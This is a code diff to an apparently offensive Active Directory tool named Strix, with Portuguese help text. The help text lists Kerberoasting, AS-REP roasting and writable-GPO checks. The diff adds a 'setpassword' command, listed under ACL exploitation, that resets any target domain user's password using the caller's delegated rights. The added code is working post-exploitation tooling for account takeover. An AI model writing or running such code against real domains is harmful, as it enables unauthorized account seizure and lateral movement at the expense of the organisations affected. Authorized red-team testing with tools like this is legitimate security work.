@@ -6,6 +6,7 @@ using System.Threading;
 using System.Collections.Generic;
 using System.Text.RegularExpressions;
 using System.DirectoryServices.ActiveDirectory;
+using System.DirectoryServices.AccountManagement;
 
 namespace Strix
 {
@@ -66,6 +67,12 @@ namespace Strix
                 case "delegations":
                     FindDelegations();
                     break;
+                case "setpassword":
+                    if (args.Length >= 3)
+                        SetNewPassword(args);
+                    else
+                        Console.WriteLine("[-] Usage: Strix.exe setpassword <username> <new-password>");
+                    break;
                 case "gpos":
                     FindGPOs();
                     break;
@@ -123,6 +130,8 @@ namespace Strix
             Console.WriteLine("    Strix.exe kerberoast  (Contas alvo de Kerberoasting)");
             Console.WriteLine("    Strix.exe asrep       (Contas com AS-REP Roasting)");
             Console.WriteLine("    Strix.exe delegations (Unconstrained, Constrained, RBCD)");
+            Console.WriteLine("  Exploração de ACLs:");
+            Console.WriteLine("    Strix.exe setpassword (Setar senha para uma conta)");
             Console.WriteLine("  GPOs (Group Policies):");
             Console.WriteLine("    Strix.exe gpos          (Listar todas as GPOs)");
             Console.WriteLine("    Strix.exe writeablegpos (GPOs com permissoes nao-padrao)");
@@ -1551,6 +1560,81 @@ namespace Strix
             catch (Exception ex)
             {
                 PrintColored("[-] Erro ao criar GPO: " + ex.Message, ConsoleColor.Red);
+            }
+        }
+
+
+        public static void SetNewPassword(string[] args)
+        {
+            if (args.Length < 3)
+            {
+                Console.WriteLine(
+                    "Usage: Strix.exe setpassword <username> <new-password>"
+                );
+                return;
+            }
+
+            string identity = args[1];
+            string newPassword = args[2];
+
+            try
+            {
+                using (WindowsIdentity currentIdentity =
+                       WindowsIdentity.GetCurrent())
+                {
+                    Console.WriteLine(
+                        "[*] Current identity: " + currentIdentity.Name
+                    );
+
+                    Console.WriteLine(
+                        "[*] Authentication: " + currentIdentity.IsAuthenticated
+                    );
+                }
+
+                using (PrincipalContext context =
+                       new PrincipalContext(ContextType.Domain))
+                {
+                    using (UserPrincipal user =
+                           UserPrincipal.FindByIdentity(context, identity))
+                    {
+                        if (user == null)
+                        {
+                            Console.WriteLine(
+                                "[!] User '" + identity + "' not found."
+                            );
+                            return;
+                        }
+
+                        Console.WriteLine(
+                            "[*] Target: " + user.SamAccountName
+                        );
+
+                        user.SetPassword(newPassword);
+                        user.Save();
+
+                        Console.WriteLine(
+                            "[+] Password successfully reset."
+                        );
+                    }
+                }
+            }
+            catch (UnauthorizedAccessException)
+            {
+                Console.WriteLine(
+                    "[!] Insufficient permissions."
+                );
+            }
+            catch (PrincipalOperationException ex)
+            {
+                Console.WriteLine(
+                    "[!] Active Directory error: " + ex.Message
+                );
+            }
+            catch (Exception ex)
+            {
+                Console.WriteLine(
+                    "[!] Error: " + ex.Message
+                );
             }
         }
 
